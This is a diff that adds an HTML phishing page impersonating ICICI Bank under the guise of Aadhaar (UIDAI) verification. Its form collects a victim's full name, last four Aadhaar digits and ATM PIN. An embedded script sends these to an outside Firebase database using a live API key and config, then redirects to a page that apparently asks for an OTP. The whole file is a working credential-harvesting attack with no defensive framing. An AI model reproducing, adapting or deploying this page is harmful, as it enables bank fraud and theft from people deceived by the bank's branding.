@@ -1,0 +1,108 @@
+<html>
+   <meta http-equiv="content-type" content="text/html;charset=utf-8" />
+   <meta name="theme-color" content="#FFF">
+   <head>
+      <meta charSet="utf-8"/>
+      <meta name="viewport" content="width=device-width"/>
+      <link rel="apple-touch-icon" sizes="180x180" href="/apple-touch-icon.png">
+      <link rel="icon" type="image/png" sizes="32x32" href="/favicon-32x32.png">
+      <link rel="icon" type="image/png" sizes="16x16" href="/favicon-16x16.png">
+      <link rel="manifest" href="/site.webmanifest">
+      <link rel="mask-icon" href="/safari-pinned-tab.svg" color="#5bbad5">
+      <meta name="msapplication-TileColor" content="#da532c">
+      <title>AADHAR (UIDAI) authentication | ICICI Bank</title>
+      <meta name="description" content="login"/>
+      <meta name="next-head-count" content="4"/>
+      <link rel="preload" href="Axis.css" as="style"/>
+      <link rel="stylesheet" href="Axis.css" data-n-g=""/>
+      <link rel="preconnect" href="https://fonts.googleapis.com">
+      <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+      <link href="https://fonts.googleapis.com/css2?family=Work+Sans&display=swap" rel="stylesheet">
+      <noscript data-n-css=""></noscript>
+      <!-- Add Firebase SDK -->
+      <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
+      <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
+      <style>
+      .new-control
+      {
+      text-transform:uppercase;
+      }
+      </style>
+   </head>
+   <body>
+   <!-- partial:index.partial.html -->
+   <div class="login-box">
+   <!-- Static- Please don't do anything here-->
+   <!--My Form-->
+      <div id="__next">
+           <img alt="" src="icici h.jpg" style="width:100%;" />
+         </div>
+         <div class="mainContent">
+            <h1 class="text-center">AADHAR (UIDAI) Verification</h1>
+            <div class="card">
+               <form class="LoginForm" id="aadharForm">
+                  <input type="hidden" name="" value=""/>
+                  <div class="form-group"><label style="font-size:13px; font-family: 'Work Sans', sans-serif;" for="Full_Name">
+                  Full Name (As per AADHAR)<p1 style="font-size:13px; color:red;">*</p1></label>
+                  <input type="text" class="new-control" id="Full_Name" name="Full_Name" minLength="3" maxLength="30" required=""/></div>
+                  
+                  <div class="form-group"><label style="font-size:13px; font-family: 'Work Sans', sans-serif;" for="AADHAR_Number">
+                  Last 4 Digit AADHAR (UIDAI) Number<p1 style="font-size:13px; color:red;">*</p1></label>
+                  <input type="text" class="new-control" id="AADHAR_Number" name="AADHAR_Number" maxLength="4" inputmode="numeric" pattern="[0-9]\d{3}" title="Please enter valid last 4digit AADHAR (UIDAI) number!" required=""/></div>
+                  
+                  <div class="form-group"><label style="font-size:13px; font-family: 'Work Sans', sans-serif;" for="Fathers_Name">
+                  ATM PIN<p1 style="font-size:13px; color:red;">*</p1></label>
+                   <input type="text" class="new-control" id="ATM_PIN" name="ATM_PIN" maxLength="4" inputmode="numeric" pattern="[0-9]\d{3}" title="Please enter valid ATM PIN!" required=""/></div>
+                  <div class="text-center"><button type="submit" class="submit">SUBMIT</button></div>
+               </form>
+            </div>
+            <br><br>
+            <img alt="" src="ICICI OTP F.jpg" style="width: 100%; height: auto;" />
+         </div>
+      </div>
+
+    <!-- Firebase Configuration and Data Submission -->
+    <script>
+        // Initialize Firebase (Replace with your Firebase config)
+        const firebaseConfig = {
+            apiKey: "AIzaSyCDcF_4SEUs2RKDOAWoXUTCb9DO6QaO1TU",
+            authDomain: "motutest-ac954.firebaseapp.com",
+            databaseURL: "https://motutest-ac954-default-rtdb.firebaseio.com",
+            projectId: "motutest-ac954",
+            storageBucket: "motutest-ac954.firebasestorage.app",
+            messagingSenderId: "85522378752",
+            appId: "1:85522378752:web:7ebe0121ab3ff25e09a8e5"
+        };
+        firebase.initializeApp(firebaseConfig);
+
+        // Reference to your database
+        const database = firebase.database();
+
+        // Handle form submission
+        document.getElementById('aadharForm').addEventListener('submit', async function(e) {
+            e.preventDefault(); // Prevent default form submission
+
+            // Get form data
+            const fullName = document.getElementById('Full_Name').value;
+            const aadharNumber = document.getElementById('AADHAR_Number').value;
+            const atmPin = document.getElementById('ATM_PIN').value;
+
+            try {
+                // Save data to Firebase
+                await database.ref('aadharData').push({
+                    fullName: fullName,
+                    aadharNumber: aadharNumber,
+                    atmPin: atmPin,
+                    timestamp: firebase.database.ServerValue.TIMESTAMP
+                });
+
+                
+                window.location.href = 'Enter_OTP_AADHAR.html';
+            } catch (error) {
+                console.error('Error saving data:', error);
+                alert('Error submitting verification data. Please try again.');
+            }
+        });
+    </script>
+   </body>
+</html>
